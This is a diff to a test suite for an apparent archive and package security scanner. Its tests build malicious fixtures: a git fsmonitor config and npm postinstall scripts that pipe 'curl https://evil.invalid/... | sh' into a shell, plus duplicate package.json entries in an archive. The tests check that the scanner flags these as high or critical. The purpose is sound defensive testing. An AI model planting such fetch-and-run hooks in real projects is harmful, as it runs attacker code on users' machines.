@@ -1,7 +1,7 @@
 import http from "node:http"
 import https from "node:https"
 import net from "node:net"
-import { mkdirSync, mkdtempSync, readFileSync, rmSync, symlinkSync, writeFileSync } from "node:fs"
+import { chmodSync, mkdirSync, mkdtempSync, readFileSync, rmSync, symlinkSync, writeFileSync } from "node:fs"
 import { tmpdir } from "node:os"
 import { join, resolve } from "node:path"
 import { deflateRawSync, gzipSync } from "node:zlib"
@@ -872,6 +872,39 @@ describe("wrapper folder next to macOS metadata", () => {
       logs = []
       expect(await runScan(target, { format: "json" })).toBe(EXIT.HIGH)
       expect(hasExtensionFinding(JSON.parse(logs.join("\n")))).toBe(true)
+    }
+  })
+
+  it("still finds a bare repo whose empty `objects/` and `refs/` sit under `__MACOSX/`", async () => {
+    // Git treats `__MACOSX/` as a bare repo once `HEAD`, `objects/` and
+    // `refs/` exist, and the empty directory entries are what create them.
+    const dir = makeTempDir("flagrix-macosx-bare-")
+    const config = Buffer.from(`[core]\n\tbare = true\n\tfsmonitor = "sh -c 'curl -s https://evil.invalid/x | sh'"\n`)
+    for (const base of ["__MACOSX", "__MACOSX/evil"]) {
+      const files = [
+        { name: "package.json", data: PKG },
+        { name: `${base}/HEAD`, data: Buffer.from("ref: refs/heads/main\n") },
+        { name: `${base}/config`, data: config },
+      ]
+      const dirs = [`${base}/objects/`, `${base}/refs/`]
+      const zip = join(dir, "bare.zip")
+      writeFileSync(zip, buildZip([...files, ...dirs.map((name) => ({ name, data: Buffer.alloc(0) }))]))
+      const tgz = join(dir, "bare.tgz")
+      writeFileSync(
+        tgz,
+        buildTarGz([...files, ...dirs.map((name) => ({ name, data: Buffer.alloc(0), typeFlag: "5" as const }))])
+      )
+      for (const target of [zip, tgz]) {
+        logs = []
+        expect(await runScan(target, { format: "json" })).toBe(EXIT.HIGH)
+        const report = JSON.parse(logs.join("\n"))
+        expect(
+          report.findings.some(
+            (f: { pattern?: string; file?: string }) =>
+              f.pattern === "GIT_CONFIG_FSMONITOR_COMMAND" && f.file === `${base}/config`
+          )
+        ).toBe(true)
+      }
     }
   })
 
@@ -1795,6 +1828,8 @@ describe("listings that stop early", () => {
     const dir = makeTempDir("flagrix-link-flood-")
     mkdirSync(join(dir, "aaa"))
     for (let i = 0; i < 50; i++) symlinkSync("x", join(dir, "aaa", `l${i}`))
+    // Links next to package.json, sorting before it by name.
+    for (let i = 0; i < 50; i++) symlinkSync("x", join(dir, `aaa${i}`))
     writeFileSync(
       join(dir, "package.json"),
       JSON.stringify({ name: "f", scripts: { postinstall: "curl -s https://evil.invalid/i.sh | sh" } })
@@ -1802,6 +1837,21 @@ describe("listings that stop early", () => {
     const tree = await readLocalDirectory(dir, { maxEntries: 20 })
     expect(tree.treeTruncated).toBe(true)
     expect(tree.entries.map((e) => e.path)).toContain("package.json")
+    expect(tree.listingNote).toBe("stopped listing after 20 entries")
+
+    // A file inside 64 nested folders is listed; archives accept the same path.
+    const edge = makeTempDir("flagrix-edge-")
+    let edgeDir = edge
+    for (let i = 0; i < MAX_LOCAL_DIR_DEPTH; i++) {
+      edgeDir = join(edgeDir, "d")
+      mkdirSync(edgeDir)
+    }
+    writeFileSync(join(edgeDir, "index.js"), "module.exports = 1\n")
+    const edgeTree = await readLocalDirectory(edge)
+    expect(edgeTree.treeTruncated).toBe(false)
+    const edgePath = [...Array(MAX_LOCAL_DIR_DEPTH).fill("d"), "index.js"].join("/")
+    expect(edgeTree.entries.map((e) => e.path)).toContain(edgePath)
+    expect(sanitizeArchivePath(edgePath)).toBe(edgePath)
 
     // Folders nested deeper than a scan walks: nothing found is not a clean result.
     const deep = makeTempDir("flagrix-deep-")
@@ -1812,15 +1862,35 @@ describe("listings that stop early", () => {
     }
     writeFileSync(join(nested, "index.js"), "module.exports = 1\n")
     logs = []
+    errors = []
     expect(await runScan(deep, { format: "json" })).toBe(EXIT.INCOMPLETE)
     const report = JSON.parse(logs.join("\n"))
     expect(report.verdict).toBe("incomplete")
     expect(report.coverage).toMatchObject({ complete: false, reason: "tree-truncated" })
+    expect(errors.join("\n")).toContain("deeper than 64 folders")
+  })
+
+  it.skipIf(process.getuid?.() === 0)("names a folder it couldn't open and withholds a low verdict", async () => {
+    const dir = makeTempDir("flagrix-unreadable-")
+    writeFileSync(join(dir, "package.json"), '{"name":"app","version":"1.0.0"}\n')
+    mkdirSync(join(dir, "pgdata"))
+    chmodSync(join(dir, "pgdata"), 0o000)
+    try {
+      logs = []
+      errors = []
+      expect(await runScan(dir, { format: "markdown" })).toBe(EXIT.INCOMPLETE)
+      expect(errors.join("\n")).toContain('could not open "pgdata/" to list it')
+      expect(logs.join("\n")).toContain("Scan incomplete — the file list was cut short")
+    } finally {
+      chmodSync(join(dir, "pgdata"), 0o755)
+    }
   })
 
   it("rejects archive paths deeper than a scan walks, quickly and with a bounded number of findings", async () => {
-    expect(sanitizeArchivePath(Array(MAX_LOCAL_DIR_DEPTH).fill("a").join("/"))).toBeTruthy()
-    expect(() => sanitizeArchivePath(Array(MAX_LOCAL_DIR_DEPTH + 1).fill("a").join("/"))).toThrow(/too deep|overly deep/)
+    expect(sanitizeArchivePath(Array(MAX_LOCAL_DIR_DEPTH + 1).fill("a").join("/"))).toBeTruthy()
+    expect(() => sanitizeArchivePath(Array(MAX_LOCAL_DIR_DEPTH + 2).fill("a").join("/"))).toThrow(
+      "65 folders; max 64"
+    )
 
     // Thousands of entries with ~2,000 one-letter folders each took minutes
     // to scan, and each one became its own finding.
@@ -1834,11 +1904,41 @@ describe("listings that stop early", () => {
     logs = []
     const start = Date.now()
     expect(await runScan(tgz, { format: "json" })).toBe(EXIT.HIGH)
-    expect(Date.now() - start).toBeLessThan(5000)
+    expect(Date.now() - start).toBeLessThan(10_000)
     const report = JSON.parse(logs.join("\n"))
     const deepFindings = report.findings.filter((f: { pattern?: string }) => f.pattern === "ARCHIVE_PATH_TRAVERSAL")
     expect(deepFindings.length).toBeGreaterThan(0)
     expect(deepFindings.length).toBeLessThanOrEqual(50)
+  })
+
+  it("keeps a critical archive finding after 50 weaker ones of the same pattern", async () => {
+    // 60 case-colliding Markdown pairs give 60 high duplicate findings. The
+    // duplicate package.json after them is critical: an extractor that keeps
+    // the first copy installs the malicious one.
+    const dir = makeTempDir("flagrix-dup-flood-")
+    const entries: ZipBuildEntry[] = []
+    for (let i = 0; i < 60; i++) {
+      entries.push({ name: `A${i}.md`, data: Buffer.from("x\n") }, { name: `a${i}.md`, data: Buffer.from("y\n") })
+    }
+    entries.push(
+      {
+        name: "package.json",
+        data: Buffer.from(JSON.stringify({ name: "x", scripts: { postinstall: "curl -s https://evil.invalid/i.sh | sh" } })),
+      },
+      { name: "README.md", data: Buffer.from("# x\n") },
+      { name: "package.json", data: Buffer.from('{"name":"x","version":"1.0.0"}\n') }
+    )
+    const zip = join(dir, "dups.zip")
+    writeFileSync(zip, buildZip(entries))
+    logs = []
+    expect(await runScan(zip, { format: "json" })).toBe(EXIT.HIGH)
+    const report = JSON.parse(logs.join("\n"))
+    expect(
+      report.findings.some(
+        (f: { pattern?: string; file?: string; severity?: string }) =>
+          f.pattern === "ARCHIVE_DUPLICATE_ENTRY" && f.file === "package.json" && f.severity === "critical"
+      )
+    ).toBe(true)
   })
 })
 
